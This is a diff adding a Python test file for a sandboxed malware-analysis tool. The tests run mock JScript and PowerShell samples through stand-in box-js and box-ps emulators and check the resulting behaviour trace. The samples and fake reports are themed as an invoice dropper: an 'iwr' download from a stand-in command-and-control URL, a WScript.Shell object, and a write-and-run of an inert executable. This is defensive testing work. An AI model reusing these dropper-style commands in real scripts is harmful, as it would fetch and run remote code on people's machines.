@@ -1,0 +1,138 @@
+"""Extended mode: a JScript runs in box-js and a PowerShell script in box-ps, inside the sandbox; what they did
+becomes the trace and what they wrote goes to Nested under its name. Stand-ins replace the tools here."""
+
+from __future__ import annotations
+
+import base64
+import hashlib
+import json
+import sys
+import textwrap
+from pathlib import Path
+
+import pytest
+
+sys.path.insert(0, str(Path(__file__).parent))
+from test_dynamic_runs import Wsl
+
+from docutracex.dynamic import hardening, images, runs, trace
+
+pytestmark = pytest.mark.skipif(sys.platform != "linux", reason="the runner prefix installs seccomp (Linux)")
+EXE = b"MZ\x90\x00" + b"inert factura 2026-0187 " * 20
+
+BOXJS = textwrap.dedent(f'''
+    import hashlib, json, os, sys
+    src = sys.argv[1]
+    out = [a.split("=", 1)[1] for a in sys.argv if a.startswith("--output-dir=")][0]
+    assert "--no-shell-error" in sys.argv and not any(a.startswith("--download") for a in sys.argv)
+    r = os.path.join(out, os.path.basename(src) + ".results")
+    os.makedirs(r)
+    exe = {EXE!r}
+    open(os.path.join(r, "1b2c3d4e-0000"), "wb").write(exe)
+    open(os.path.join(r, "9f8e7d6c-0000.js"), "w").write("var c2 = 'https://factura-sync.example.net/pago.php';")
+    iocs = [{{"type": "Sample Name", "value": {{"sample-name": "x.js"}}}},
+            {{"type": "UrlFetch", "value": {{"url": "https://factura-sync.example.net/pago.php", "method": "GET"}}}},
+            {{"type": "FileWrite", "value": {{"file": "C:\\\\Users\\\\u\\\\AppData\\\\Local\\\\Temp\\\\factura_runner.exe",
+              "contents": exe.decode("latin-1")}}}},
+            {{"type": "NewResource", "value": {{"path": "C:\\\\x", "md5": "0" * 32}}}},
+            {{"type": "Run", "value": {{"command": "factura_runner.exe FACTURA20260187"}}}}]
+    json.dump(iocs, open(os.path.join(r, "IOC.json"), "w"))
+''')
+
+BOXPS = textwrap.dedent(f'''
+    import hashlib, json, os, sys
+    a = sys.argv
+    out = a[a.index("-OutDir") + 1]
+    os.makedirs(os.path.join(out, "artifacts"))
+    exe = {EXE!r}
+    sha = hashlib.sha256(exe).hexdigest().upper()
+    open(os.path.join(out, "artifacts", sha), "wb").write(exe)
+    open(os.path.join(out, "layers.ps1"), "w").write("iwr https://factura-sync.example.net/pago.php")
+    rep = {{"Actions": [
+        {{"Behaviors": ["network"], "SubBehaviors": [], "Actor": "Invoke-WebRequest",
+          "Line": "iwr https://factura-sync.example.net/pago.php", "BehaviorProps": {{"uri": ["https://factura-sync.example.net/pago.php"]}}}},
+        {{"Behaviors": ["file_system"], "SubBehaviors": ["file_write"], "Actor": "[System.IO.File]::WriteAllBytes",
+          "Line": "[IO.File]::WriteAllBytes($p, $b)", "BehaviorProps": {{"paths": ["C:\\\\Temp\\\\upd.exe"], "content": list(exe)}}}},
+        {{"Behaviors": ["process"], "SubBehaviors": ["start_process"], "Actor": "Start-Process",
+          "Line": "Start-Process C:\\\\Temp\\\\upd.exe", "BehaviorProps": {{"processes": ["C:\\\\Temp\\\\upd.exe"]}}}}],
+        "EnvironmentProbes": {{}}, "Artifacts": {{}}}}
+    json.dump(rep, open(os.path.join(out, "report.json"), "w"))
+''')
+
+
+@pytest.fixture()
+def env(tmp_path, monkeypatch):
+    monkeypatch.setenv("DOCUTRACEX_CONFIG_DIR", str(tmp_path / "config"))
+    images.set_images_dir(str(tmp_path / "images"))
+    (tmp_path / "stub").mkdir()
+    (tmp_path / "boxjs.py").write_text(BOXJS)
+    pwsh = tmp_path / "pwsh"
+    pwsh.write_text(f"#!{sys.executable}\n" + "import runpy, sys\nsys.argv = sys.argv[4:]\nrunpy.run_path(sys.argv[0], run_name='__main__')\n")
+    pwsh.chmod(0o755)
+    (tmp_path / "boxps.py").write_text(BOXPS)
+    monkeypatch.setattr(runs, "XTOOLS", {"node": sys.executable, "boxjs": str(tmp_path / "boxjs.py"),
+                                          "pwsh": str(pwsh), "boxps": str(tmp_path / "boxps.py")})
+    tar = tmp_path / "images" / "dtx-sandbox-1.tar"
+    tar.write_bytes(b"image")
+    info = {"distro": "dtx-sandbox", "file": tar.name, "path": str(tar), "sha256": hashlib.sha256(b"image").hexdigest(),
+            "created": "2026-12-02T00:00:00Z", "tools": {"speakeasy": "2.1.0", "box-js": "1.9.29",
+                                                          "PowerShell": "7.4.6", "box-ps": "f9d9498b9897"}}
+    tar.with_suffix(".json").write_text(json.dumps(info))
+    return tmp_path
+
+
+def _run(env, data: bytes, name: str):
+    w = Wsl()
+    r = runs.execute(data, name, run=w.run, popen=w.popen(env / "stub"), exe="wsl.exe")
+    assert r["state"] == "done", (r["error"], r["stderr"][-1500:])
+    zipped = base64.b64decode(r["result"].get("dropped_zip_b64") or "")
+    return r, trace.build(r["result"], env / "t", zipped)
+
+
+def test_kind_by_extension() -> None:
+    assert runs.kind_of(b"var a=1", "factura.JS") == "js" and runs.kind_of(b"#@~^", "x.jse") == "js"
+    assert runs.kind_of(b"iex 1", "x.ps1") == "ps" and runs.kind_of(b"MZ", "x.js") == "pe"
+    assert runs.kind_of(b"var a=1") == "shellcode"
+
+
+def test_jscript_in_box_js(env) -> None:
+    r, t = _run(env, b"// factura 2026-0187\r\nvar sh = new ActiveXObject('WScript.Shell');", "factura.js")
+    assert r["kind"] == "js" and r["result"]["tool"] == "box-js"
+    assert any("Extended mode" in w for w in r["warnings"])
+    assert [c["api"] for c in t["calls"]] == ["box-js.UrlFetch", "box-js.FileWrite", "box-js.Run"]
+    assert t["processes"][0]["command_line"] == "factura_runner.exe FACTURA20260187"
+    names = {d["name"]: d["source"] for d in t["dumps"]}
+    exe = next(n for n in names if n.endswith("_factura_runner.exe"))
+    assert "Temp\\factura_runner.exe" in names[exe] and any(n.endswith(".js") for n in names)
+    assert any(i["value"] == "https://factura-sync.example.net/pago.php" for i in t["iocs"])
+    # the contents went to the zip, the report keeps a clipped copy
+    assert len(json.dumps(r["result"]["report"])) < 20000
+
+
+def test_powershell_in_box_ps(env) -> None:
+    r, t = _run(env, b"# factura 2026-0187\r\niwr https://factura-sync.example.net/pago.php", "factura.ps1")
+    assert r["result"]["tool"] == "box-ps"
+    assert [c["cat"] for c in t["calls"]] == ["network", "file", "process"]
+    assert t["network"][0]["url"].endswith("/pago.php") and t["files"][0]["path"] == "C:\\Temp\\upd.exe"
+    assert t["processes"] and {d["name"] for d in t["dumps"]} >= {"layers.ps1"}
+    assert any(d["name"].endswith("_upd.exe") and "upd.exe" in d["source"] for d in t["dumps"])
+    assert "[" in json.dumps(r["result"]["report"]) and "bytes]" in json.dumps(r["result"]["report"])
+
+
+def test_an_image_without_the_tools_is_refused(env) -> None:
+    m = env / "images" / "dtx-sandbox-1.json"
+    info = json.loads(m.read_text())
+    info["tools"] = {"speakeasy": "2.1.0"}
+    m.write_text(json.dumps(info))
+    w = Wsl()
+    r = runs.execute(b"iex 1", "x.ps1", run=w.run, popen=w.popen(env / "stub"), exe="wsl.exe")
+    assert r["state"] == "failed" and "prepare_dtx.sh again" in r["error"] and not w.calls
+
+
+def test_checks_report_the_extended_tools() -> None:
+    from test_dynamic_hardening import HARDENED
+    text = HARDENED + "\n@@xtools\nbox-js 1.9.29\npwsh 7.4.6\nbox-ps f9d9498b98976b026e7ba13ec3e8404fa0e19557\n"
+    c = {x["id"]: x for x in hardening.judge(text)}
+    assert c["tool:box-js"]["ok"] and c["tool:powershell"]["detail"] == "7.4.6" and "pin:box-ps" not in c
+    c = {x["id"]: x for x in hardening.judge(HARDENED + "\n@@xtools\nbox-js -\npwsh 7.5.0\nbox-ps -\n")}
+    assert not c["tool:box-js"]["ok"] and c["tool:box-js"]["warn"] and c["pin:powershell"]["warn"]
